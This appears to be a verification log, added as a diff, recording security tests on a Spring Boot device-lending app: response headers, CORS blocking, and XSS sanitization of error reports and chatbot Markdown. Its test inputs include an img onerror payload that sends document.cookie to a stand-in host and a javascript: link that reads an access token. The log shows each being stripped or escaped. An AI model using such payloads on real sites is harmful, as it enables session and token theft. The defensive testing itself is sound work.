@@ -1,0 +1,65 @@
+====================================================================
+[AFTER] TASK 3 SECURITY VERIFICATION EVIDENCE - THIETBI247 SPRING BOOT
+Timestamp: 2026-12-10T17:35:26.742514700
+Branch: feat/thuong-xss-ui-report (Post-Remediation Hardened)
+====================================================================
+
+--- [AFTER-1] HTTP RESPONSE HEADERS (GET /api/admin/device) ---
+HTTP Status: 200
+  Content-Security-Policy: [default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; font-src 'self' https://fonts.gstatic.com; img-src 'self' data: https://res.cloudinary.com https:; connect-src 'self' http://localhost:8081 http://localhost:5173; frame-src https://www.google.com; frame-ancestors 'none'; object-src 'none'; base-uri 'self'; form-action 'self']
+  X-Content-Type-Options: [nosniff]
+  X-Frame-Options: [DENY]
+  Referrer-Policy: [strict-origin-when-cross-origin]
+  Permissions-Policy: [geolocation=(), microphone=(), camera=(), payment=(), usb=()]
+  X-XSS-Protection: [0]
+  Cross-Origin-Resource-Policy: [same-site]
+  Cache-Control: [no-store, no-cache, must-revalidate, max-age=0]
+  Pragma: [no-cache]
+  Vary: [Origin, Access-Control-Request-Method, Access-Control-Request-Headers]
+  Content-Type: [application/json]
+  Content-Security-Policy present?: true
+  Referrer-Policy present?: true
+  Permissions-Policy present?: true
+
+--- [AFTER-2] STRICT CORS PREFLIGHT VERIFICATION ---
+Untrusted Header (X-Custom-Attacker-Header) Status: 403 (BLOCKED)
+Untrusted Origin (https://evil-attacker.example) Status: 403 (BLOCKED)
+Allowed Origin + Allowed Headers Status: 200 (ALLOWED)
+  Access-Control-Allow-Origin: http://localhost:5173
+  Access-Control-Allow-Headers: Authorization, Content-Type
+
+--- [AFTER-3] STORED XSS SANITIZATION IN ERROR REPORT (POST /api/admin/error_report) ---
+Request Payload: {"requestBorrow_id":"06a997e8-fbb4-49c2-8ce9-1ac1b81ae713","description":"Man hinh nhap nhay <script>alert('STORED_XSS_REPORT')</script><img src=x onerror=fetch('http://evil.test/?c='+document.cookie)>"}
+HTTP Status: 201
+Response Body: {"code":1000,"message":"Error report created successfully","status":"CREATED","data":{"id":"09d10057-8a6e-4a13-85ab-2caf34483816","description":"Man hinh nhap nhay","errorDate":"17:35:29 10/12/2026","device":"MacBook Pro","image":"","status":"PENDING","technician":"","taskStatus":"","technicianNote":""},"timestamp":"17:35:29 10-12-2026"}
+Persisted DB Value (error_report.description): Man hinh nhap nhay
+Contains raw <script> tag in DB?: false
+Contains raw onerror handler in DB?: false
+Pure XSS-only payload HTTP Status: 400 (REJECTED)
+
+--- [AFTER-4] CHATBOT SAFE MARKDOWN -> ALLOWLISTED HTML ---
+AI Raw Markdown Output:
+Huong dan kiem tra:
+
+<img src=x onerror="alert('XSS_CHATBOT_EXECUTED')">
+
+[Bam vao day de sua loi](javascript:alert(localStorage.getItem('accessToken')))
+
+**Luu y:** Truy cap [Tai lieu chinh thuc](https://thietbi247.vn/help)
+ChatAIService Safe HTML Output:
+<p>Huong dan kiem tra:</p>
+<p>&lt;img src=x onerror=&quot;alert('XSS_CHATBOT_EXECUTED')&quot;&gt;</p>
+<p><a>Bam vao day de sua loi</a></p>
+<p><strong>Luu y:</strong> Truy cap <a href="https://thietbi247.vn/help" target="_blank" rel="noopener noreferrer">Tai lieu chinh thuc</a></p>
+
+Contains unescaped <img onerror=...>?: false
+Contains executable javascript: URI?: false
+Preserves safe Markdown formatting (<strong>, safe https link)?: true
+
+--- [AFTER-5] NOTIFICATION & DEVICE API SANITIZED OUTPUT ---
+GET /api/admin/notification/myinfo Status: 200
+Notification Response: {"code":1000,"message":"Get notification successfully","status":"OK","data":[{"id":"66399e0a-5643-4ffa-9ff7-7860eafcd3e8","content":"Phê duyệt mượn thiết bị: APPROVED - Lý do: Dong y su dung can than","notificationDate":"2026-12-10T17:35:29.199863","user":{"id":"03bc9c30-d834-4245-b691-3e31ca0789f5","userName":"admin","email":"admin@gmail.com","phone":"028349234","address":"Đà Nẵng","room":101,"roles":null},"approval":{"id":"07137a93-d823-4496-a783-fe6b127137b2","status":"APPROVED","type":"REQUEST_BORROW","requestDate":"2026-12-10T17:35:28.861428","approveDate":"2026-12-10T17:35:29.19101","requestBorrowId":"06a997e8-fbb4-49c2-8ce9-1ac1b81ae713","device":{"id":"d051b430-8388-4dfb-ac36-09c33a6db793","productName":"MacBook Pro","status":"AVAILABLE","image":"","quantity":5,"description":"May bi nong","categoryId":"Laptop"}},"read":true}],"timestamp":"17:35:31 10-12-2026"}
+
+--- [AFTER-6] ACTUATOR ENDPOINT HARDENING (GET /actuator/health) ---
+HTTP Status (even for ADMIN): 403 (DENIED BY SecurityFilterChain)
+
